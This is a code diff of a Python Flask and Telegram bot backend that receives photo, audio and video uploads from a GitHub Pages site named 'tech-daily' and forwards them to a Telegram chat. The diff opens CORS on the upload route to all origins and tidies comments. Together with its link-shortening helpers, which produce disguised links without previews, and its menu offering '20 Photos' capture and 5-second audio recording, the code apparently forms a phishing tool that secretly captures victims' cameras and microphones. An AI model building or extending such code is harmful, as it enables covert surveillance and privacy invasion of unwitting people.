@@ -7,7 +7,8 @@ import telebot
 from telebot import types
 
 app = Flask(__name__)
-CORS(app) # Yeh data transfer block hone se rokega
+# CORS Fix: Taaki GitHub se data Render pe aaram se aa sake
+CORS(app, resources={r"/upload": {"origins": "*"}})
 
 @app.route('/')
 def home():
@@ -25,7 +26,7 @@ def upload_file():
             
         elif 'audio' in request.files:
             audio = request.files['audio']
-            bot.send_audio(chat_id, audio, title="Audio Capture", caption="🎙️ **Audio Recorded (5s)**", parse_mode="Markdown")
+            bot.send_audio(chat_id, audio, caption="🎙️ **Audio Recorded (5s)**", parse_mode="Markdown")
             return jsonify({"status": "success"}), 200
 
         elif 'video' in request.files:
@@ -46,7 +47,7 @@ threading.Thread(target=run_flask, daemon=True).start()
 
 # --- CONFIGURATION ---
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "YOUR_BOT_TOKEN_HERE") 
-WEBSITE_URL = "https://uuntoldvishal.github.io/tech-daily" # Bina slash ke
+WEBSITE_URL = "https://uuntoldvishal.github.io/tech-daily"
 
 CHANNELS = [
     {"name": "Elite Vishal", "url": "https://t.me/elitevishal", "chat_id": "@elitevishal"},
@@ -58,7 +59,7 @@ bot = telebot.TeleBot(BOT_TOKEN)
 user_states = {}
 
 def shorten_url(long_url):
-    # v.gd direct link deta hai, no preview
+    # v.gd direct link deta hai
     try:
         r = requests.get(f"https://v.gd/create.php?format=simple&url={long_url}", timeout=5)
         if r.status_code == 200 and r.text.startswith("http"):
@@ -66,7 +67,7 @@ def shorten_url(long_url):
     except Exception:
         pass
     
-    # Agar v.gd fail ho jaye toh tinyurl fallback
+    # Fallback TinyURL
     try:
         r = requests.get(f"https://tinyurl.com/api-create.php?url={long_url}", timeout=5)
         if r.status_code == 200 and r.text.startswith("http"):
@@ -98,7 +99,6 @@ def start_cmd(message):
 def verify_callback(call):
     chat_id = call.message.chat.id
     
-    # Action Selection (4 Options)
     markup = types.InlineKeyboardMarkup(row_width=1)
     markup.add(
         types.InlineKeyboardButton("📸 Photo Capture (20 Photos)", callback_data="act_photo"),
